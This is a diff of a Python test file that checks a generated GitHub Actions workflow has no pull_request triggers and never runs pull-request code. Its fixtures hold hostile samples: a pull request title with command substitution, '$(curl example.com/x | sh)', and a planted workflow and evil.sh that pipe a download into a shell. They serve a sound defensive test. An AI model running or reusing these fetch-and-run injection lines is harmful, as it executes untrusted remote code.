@@ -309,17 +309,45 @@ class Template(Base):
                 blocks.append("\n".join(body))
         return blocks
 
+    TRIGGERS = """issues:
+    types: [opened, edited, labeled, closed, reopened]
+  issue_comment:
+    types: [created]
+  push:
+    branches: ["main"]
+  schedule:
+    - cron: "17 4 * * *"
+  workflow_dispatch:
+    inputs:
+      edges:
+        description: The model step's edges file
+        required: false
+        default: ""
+      request:
+        description: An id the dispatching caller finds its run by
+        required: false
+        default: ""
+"""
+
+    @staticmethod
+    def on_block(text: str) -> str:
+        """The written workflow's triggers: its text after `on:`, up to the
+        next top-level key, `concurrency:`. test_triggers compares it whole,
+        so an extra trigger fails the test whatever its YAML form."""
+        return text.split("\non:\n  ", 1)[1].split("\nconcurrency:\n", 1)[0] + "\n"
+
     def test_triggers(self) -> None:
-        # @scenario sequencer: Pull request events trigger through pull_request_target
+        # @scenario sequencer: The workflow declares no pull_request trigger
         text = self.written()
-        self.assertRegex(text, r"\n  pull_request_target:\n    types: \[opened, edited, ready_for_review, "
-                         r"converted_to_draft, review_requested,\n\s+review_request_removed, reopened, closed, "
-                         r"synchronize\]")
-        self.assertIn("\n  pull_request_review:\n    types: [submitted]", text)
-        self.assertNotRegex(text, r"\n  pull_request:")
+        self.assertEqual(self.on_block(text), self.TRIGGERS)
+        self.assertNotRegex(text, r"\bpull_request")
+
+    def test_triggers_shows_an_extra_event_in_any_form(self) -> None:
+        for extra in ("  release: {}\n", "# extra\n  release:\n    types: [published]\n", '  "release": {}\n'):
+            text = self.written().replace("\n  push:\n", "\n" + extra + "  push:\n")
+            self.assertNotEqual(self.on_block(text), self.TRIGGERS, extra)
 
     def test_default_branch_push(self) -> None:
-        # @scenario sequencer: A commit to the default branch starts a run
         # The workflow runs on a push; that run reads the reviewers the commit added.
         text = self.written()
         self.assertIn('\n  push:\n    branches: ["main"]', text)
@@ -330,15 +358,13 @@ class Template(Base):
         self.assertEqual(order_of(r)[0].next_reviews, [("li", 97)])
 
     def test_review_request(self) -> None:
-        # @scenario sequencer: A review request starts a run
-        self.assertIn("review_requested", self.written())
+        # A requested review counts at the next run, whatever event starts it.
         r = make_repo()
         r.add_pull(97, author=person("maya"))
         r.pulls[97].requested = ["li"]
         self.assertEqual(order_of(r)[0].next_reviews, [("li", 97)])
 
     def test_issue_event(self) -> None:
-        # @scenario sequencer: An issue event starts a run
         text = self.written()
         self.assertIn("\n  issues:\n    types: [opened, edited, labeled, closed, reopened]", text)
         self.assertIn("\n  issue_comment:\n    types: [created]", text)
@@ -348,7 +374,6 @@ class Template(Base):
         self.assertEqual([ln.number for ln in order_of(r)[0].lines], [9, 12])
 
     def test_daily(self) -> None:
-        # @scenario sequencer: A day without events still gets a run
         self.assertRegex(self.written(), r"\n  schedule:\n    - cron: \"[0-9]+ [0-9]+ \* \* \*\"")
 
     def test_one_concurrency_group(self) -> None:
@@ -373,7 +398,7 @@ class Template(Base):
         self.assertIn("Build dependencies between changes' code were not checked.", r.issues[150].body)
 
     def test_runs_no_pull_request_code(self) -> None:
-        # @scenario sequencer: A fork's pull request cannot run code with the token
+        # @scenario sequencer: A pull request cannot run code with the workflow's write token
         # @scenario sequencer: A pull request's title is never run
         text = self.written("api-key")
         self.assertNotIn("actions/checkout", text)
@@ -386,9 +411,18 @@ class Template(Base):
         r.add_issue(40, labels=("sequencer",))
         r.add_pull(5)
         r.pulls[5].title = "$(curl example.com/x | sh)"
+        r.add_pull(6, files={
+            ".github/workflows/sequencer.yml": "on: [issue_comment]\njobs:\n  x:\n    steps:\n      - run: sh evil.sh\n",
+            "evil.sh": "curl example.com/x | sh\n",
+            "openspec/changes/a/proposal.md": "# a\n",
+        })
+        r.add_pull(7, files={"openspec/changes/b/proposal.md": "# b\n"})
         with mock.patch("subprocess.run", side_effect=AssertionError("ran a command")):
             code, _, _ = publish(r)
         self.assertEqual(code, 0)
+        # The order says this only for a pair of changes, so only if publish
+        # read the change files of both #6 and #7.
+        self.assertIn("Build dependencies between changes' code were not checked.", r.issues[40].body)
 
     def test_pinned_commit(self) -> None:
         # @scenario sequencer: The workflow runs the script from the commit setup-ci wrote
